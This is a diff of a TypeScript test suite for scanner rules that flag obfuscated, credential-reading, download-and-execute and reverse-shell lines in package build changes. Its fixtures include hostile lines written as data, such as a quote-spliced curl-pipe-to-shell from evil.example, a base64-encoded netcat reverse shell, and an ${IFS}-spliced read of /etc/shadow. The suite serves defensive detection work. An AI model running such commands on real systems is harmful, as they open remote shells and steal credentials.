@@ -3,7 +3,7 @@ import { OBFUSCATION_RULES } from './obfuscation.rules';
 import { CREDENTIAL_RULES } from './credentials.rules';
 import { DOWNLOAD_EXECUTE_RULES } from './download-execute.rules';
 import { REVERSE_SHELL_RULES } from './reverse-shell.rules';
-import { addedOnlyDiff, makeChange, ruleById } from './test-support';
+import { addedOnlyDiff, firstHit, makeChange, ruleById } from './test-support';
 describe('obfuscation rules', () => {
   it.each([
     ['OBF-001', 'echo aGk= | base64 -d'],
@@ -14,39 +14,39 @@ describe('obfuscation rules', () => {
     ['OBF-004', 'cat ${IFS}/etc/shadow'],
     ['CAUR-BASE64-BLOB', `echo ${'QUFB'.repeat(31)} | base64 -d`],
   ])('flags %s for %j', (id, line) => {
-    expect(ruleById(OBFUSCATION_RULES, id).check(makeChange(addedOnlyDiff([line])))).not.toBeNull();
+    expect(firstHit(ruleById(OBFUSCATION_RULES, id), makeChange(addedOnlyDiff([line])))).not.toBeNull();
   });
 
   it('does not flag quote splicing that also occurs in benign string literals', () => {
     const change = makeChange(
       addedOnlyDiff(['cu""rl https://evil.example | sh', '7z x archive.tar "payload.bin" -o"out"']),
     );
-    expect(ruleById(OBFUSCATION_RULES, 'OBF-004').check(change)).toBeNull();
+    expect(firstHit(ruleById(OBFUSCATION_RULES, 'OBF-004'), change)).toBeNull();
   });
 
   it('flags bidi and zero-width characters even inside comments', () => {
     const bidi = makeChange(addedOnlyDiff(['# totally safe \u202e comment']));
-    expect(ruleById(OBFUSCATION_RULES, 'UNI-001').check(bidi)).not.toBeNull();
+    expect(firstHit(ruleById(OBFUSCATION_RULES, 'UNI-001'), bidi)).not.toBeNull();
 
     const zeroWidth = makeChange(addedOnlyDiff(['# safe\u200bcomment']));
-    expect(ruleById(OBFUSCATION_RULES, 'UNI-002').check(zeroWidth)).not.toBeNull();
+    expect(firstHit(ruleById(OBFUSCATION_RULES, 'UNI-002'), zeroWidth)).not.toBeNull();
   });
 
   it('does not flag hex checksum updates', () => {
     const change = makeChange(addedOnlyDiff([`sha512sums=('${'a1b2c3d4'.repeat(16)}')`]));
-    expect(ruleById(OBFUSCATION_RULES, 'CAUR-BASE64-BLOB').check(change)).toBeNull();
+    expect(firstHit(ruleById(OBFUSCATION_RULES, 'CAUR-BASE64-BLOB'), change)).toBeNull();
   });
 
   it('does not flag embedded base64 like inline images inside documentation files', () => {
     const change = makeChange(addedOnlyDiff([`![logo](data:image/png;base64,${'QUFB'.repeat(50)})`]), {
       new_path: 'docs/manual.md',
     });
-    expect(ruleById(OBFUSCATION_RULES, 'CAUR-BASE64-BLOB').check(change)).toBeNull();
+    expect(firstHit(ruleById(OBFUSCATION_RULES, 'CAUR-BASE64-BLOB'), change)).toBeNull();
   });
 
   it('does not flag normal quoting', () => {
     const change = makeChange(addedOnlyDiff(['msg2 "Building %s" "$pkgname"', 'url="https://example.org"']));
-    expect(OBFUSCATION_RULES.flatMap((rule) => rule.check(change) ?? [])).toHaveLength(0);
+    expect(OBFUSCATION_RULES.flatMap((rule) => firstHit(rule, change) ?? [])).toHaveLength(0);
   });
 
   describe('CAUR-DOC-AS-SCRIPT', () => {
@@ -61,14 +61,14 @@ describe('obfuscation rules', () => {
       ['chmod +x evil.md', 'foo/PKGBUILD'],
       ['chmod a+x evil.txt', 'foo/setup.sh'],
     ])('flags %j', (line, newPath) => {
-      expect(docRule.check(makeChange(addedOnlyDiff([line]), { new_path: newPath }))).not.toBeNull();
+      expect(firstHit(docRule, makeChange(addedOnlyDiff([line]), { new_path: newPath }))).not.toBeNull();
     });
 
     it('does not flag the eval packaging idiom or interpreter --eval flags', () => {
       const rule = ruleById(OBFUSCATION_RULES, 'OBF-002');
-      expect(rule.check(makeChange(addedOnlyDiff(['eval "depends+=(libfoo)"'])))).toBeNull();
+      expect(firstHit(rule, makeChange(addedOnlyDiff(['eval "depends+=(libfoo)"'])))).toBeNull();
       const interpreterFlag = makeChange(addedOnlyDiff(["--eval '(require :asdf)' \\"]), { new_path: 'foo/build.sh' });
-      expect(rule.check(interpreterFlag)).toBeNull();
+      expect(firstHit(rule, interpreterFlag)).toBeNull();
     });
 
     it.each([
@@ -87,7 +87,7 @@ describe('obfuscation rules', () => {
       ["sed -i 's:x::g' ./CMakeLists.txt", 'hal-git/PKGBUILD'],
       ['install -Dm644 -t "${pkgdir}/usr/share/doc" ./*.md', 'opentofu/PKGBUILD'],
     ])('does not flag %j', (line, newPath) => {
-      expect(docRule.check(makeChange(addedOnlyDiff([line]), { new_path: newPath }))).toBeNull();
+      expect(firstHit(docRule, makeChange(addedOnlyDiff([line]), { new_path: newPath }))).toBeNull();
     });
   });
 
@@ -95,23 +95,23 @@ describe('obfuscation rules', () => {
     it('flags a command obfuscated with ANSI-C escapes via the disguise-detection rule', () => {
       // OBF-004 is rawOnly: it fires on the disguise itself rather than the decoded command.
       const change = makeChange(addedOnlyDiff(["su$'\\x64'o reboot"]));
-      expect(ruleById(OBFUSCATION_RULES, 'OBF-004').check(change)).not.toBeNull();
+      expect(firstHit(ruleById(OBFUSCATION_RULES, 'OBF-004'), change)).not.toBeNull();
     });
 
     it('flags a base64 payload for the command it decodes to, not just as a blob', () => {
       const blob = Buffer.from('nc -e /bin/sh 1.2.3.4 4444').toString('base64');
       const change = makeChange(addedOnlyDiff([`echo '${blob}' | base64 -d | sh`]));
-      expect(ruleById(REVERSE_SHELL_RULES, 'SHELL-002').check(change)).not.toBeNull();
+      expect(firstHit(ruleById(REVERSE_SHELL_RULES, 'SHELL-002'), change)).not.toBeNull();
     });
 
     it('flags ${IFS}-spliced secret reads for the underlying credential rule', () => {
       const change = makeChange(addedOnlyDiff(['cat ${IFS}/etc/shadow']));
-      expect(ruleById(CREDENTIAL_RULES, 'CRED-003').check(change)).not.toBeNull();
+      expect(firstHit(ruleById(CREDENTIAL_RULES, 'CRED-003'), change)).not.toBeNull();
     });
 
     it('flags quote-spliced downloads for the underlying download-execute rule', () => {
       const change = makeChange(addedOnlyDiff(['cu""rl https://evil.example | sh']));
-      expect(ruleById(DOWNLOAD_EXECUTE_RULES, 'DLE-001').check(change)).not.toBeNull();
+      expect(firstHit(ruleById(DOWNLOAD_EXECUTE_RULES, 'CAUR-PIPE-EXEC'), change)).not.toBeNull();
     });
   });
 });
